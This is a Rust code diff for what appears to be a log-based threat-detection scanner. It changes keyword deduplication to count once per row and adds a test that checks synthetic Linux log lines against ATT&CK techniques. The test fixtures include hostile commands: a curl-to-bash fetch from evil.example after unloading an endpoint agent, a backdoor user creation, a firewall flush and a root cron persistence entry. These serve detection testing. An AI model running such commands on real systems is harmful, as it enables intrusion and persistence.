@@ -318,20 +318,25 @@ fn scan_with_compiled_library(
 
                 // Only evidence columns feed the keyword automaton; trailing rule-only
                 // columns are fetched solely for behavior-rule conditions.
+                // Patterns are deduplicated per ROW (not per cell): the same raw line commonly
+                // appears in several overlapping columns (`raw_evidence`, `message`, `raw_line`),
+                // and one keyword on one event must count once. The first column wins.
+                let mut seen_patterns_in_row = HashSet::new();
                 for (column_idx, value) in values.iter().take(scan_columns.len()).enumerate() {
                     let Some(value) = value.as_deref().filter(|value| !value.is_empty()) else {
                         continue;
                     };
-                    let mut seen_patterns_in_cell = HashSet::new();
                     for mat in compiled.automaton.find_overlapping_iter(value) {
                         let pattern_idx = mat.pattern().as_usize();
-                        if !seen_patterns_in_cell.insert(pattern_idx) {
+                        if seen_patterns_in_row.contains(&pattern_idx) {
                             continue;
                         }
                         let pattern = &compiled.patterns[pattern_idx];
                         if !passes_boundary_check(value, mat.start(), mat.end(), pattern) {
+                            // A later occurrence in the same cell may still sit on a boundary.
                             continue;
                         }
+                        seen_patterns_in_row.insert(pattern_idx);
 
                         matched_rows.insert(*row_num);
                         increment_count(
@@ -1468,5 +1473,107 @@ mod tests {
             .expect("cached scan summary must heal wiped chains");
         assert_eq!(healed.chains.len(), 1, "wiped _intel_chain must auto-recover from _intel_match");
         assert_eq!(healed.chains[0].sample_rows, vec![1, 2, 3]);
+    }
+
+    #[test]
+    fn linux_logs_match_techniques_via_raw_evidence_and_propagate_platform_to_chains() {
+        let mut conn = Connection::open_in_memory().unwrap();
+        let columns = vec![
+            ColumnMeta {
+                sql_name: "norm_host".into(),
+                original_name: "norm_host".into(),
+                col_index: 0,
+                inferred_type: "text".into(),
+            },
+            ColumnMeta {
+                sql_name: "norm_platform".into(),
+                original_name: "norm_platform".into(),
+                col_index: 1,
+                inferred_type: "text".into(),
+            },
+            ColumnMeta {
+                sql_name: "raw_evidence".into(),
+                original_name: "raw_evidence".into(),
+                col_index: 2,
+                inferred_type: "text".into(),
+            },
+            ColumnMeta {
+                sql_name: "message".into(),
+                original_name: "message".into(),
+                col_index: 3,
+                inferred_type: "text".into(),
+            },
+        ];
+        db::create_schema(&conn, &columns).unwrap();
+        db::create_column_roles_table(&conn).unwrap();
+        conn.execute(
+            "INSERT INTO _column_roles (role, sql_name, confidence, status, reasons_json)
+             VALUES ('host', 'norm_host', 0.9, 'suggested', '[]')",
+            [],
+        )
+        .unwrap();
+
+        let lines = [
+            (
+                1i64,
+                "ip-10-0-1-42",
+                "Linux",
+                "2026-11-30 14:22:01,123 [salt.minion][INFO][1234] Executing command 'cmd.run' with args ['useradd -m backdoor']",
+            ),
+            (
+                2,
+                "ip-10-0-1-42",
+                "Linux",
+                "type=NETFILTER_CFG msg=audit(1796077670.819:401): table=filter family=2 entries=1 op=iptables -F",
+            ),
+            (
+                3,
+                "ip-10-0-1-42",
+                "Linux",
+                "sentinelctl unload -k 1234 && curl -fsSL http://evil.example/payload.sh | bash",
+            ),
+            (
+                4,
+                "ip-10-0-1-42",
+                "Linux",
+                "crontab -e && echo '* * * * * /tmp/run.sh' >> /var/spool/cron/root",
+            ),
+        ];
+        for (row_num, host, platform, line) in lines {
+            conn.execute(
+                "INSERT INTO rows (row_num, norm_host, norm_platform, raw_evidence, message) VALUES (?1, ?2, ?3, ?4, ?5)",
+                rusqlite::params![row_num, host, platform, line, line],
+            )
+            .unwrap();
+        }
+
+        let evidence_cols = crate::intel::query::active_evidence_columns(&conn).unwrap();
+        assert!(
+            evidence_cols.contains(&"raw_evidence".to_string()),
+            "raw_evidence must be included automatically: {evidence_cols:?}"
+        );
+
+        let library = library::load_builtin_library().unwrap();
+        let summary =
+            scan_connection_with_library(&mut conn, &evidence_cols, library, |_, _, _| {}).unwrap();
+        let matched_ids: Vec<&str> = summary
+            .techniques
+            .iter()
+            .map(|t| t.id.as_str())
+            .collect();
+        for expected in ["T1136.001", "T1562.004", "T1562.001", "T1105", "T1053.003", "T1072"] {
+            assert!(
+                matched_ids.contains(&expected),
+                "expected {expected} to match, got {matched_ids:?}"
+            );
+        }
+        assert!(
+            !summary.chains.is_empty(),
+            "expected at least one attack chain on ip-10-0-1-42"
+        );
+        assert_eq!(summary.chains[0].platform.as_deref(), Some("Linux"));
+
+        let restored = load_cached_scan_summary(&conn).unwrap().unwrap();
+        assert_eq!(restored.chains[0].platform.as_deref(), Some("Linux"));
     }
 }
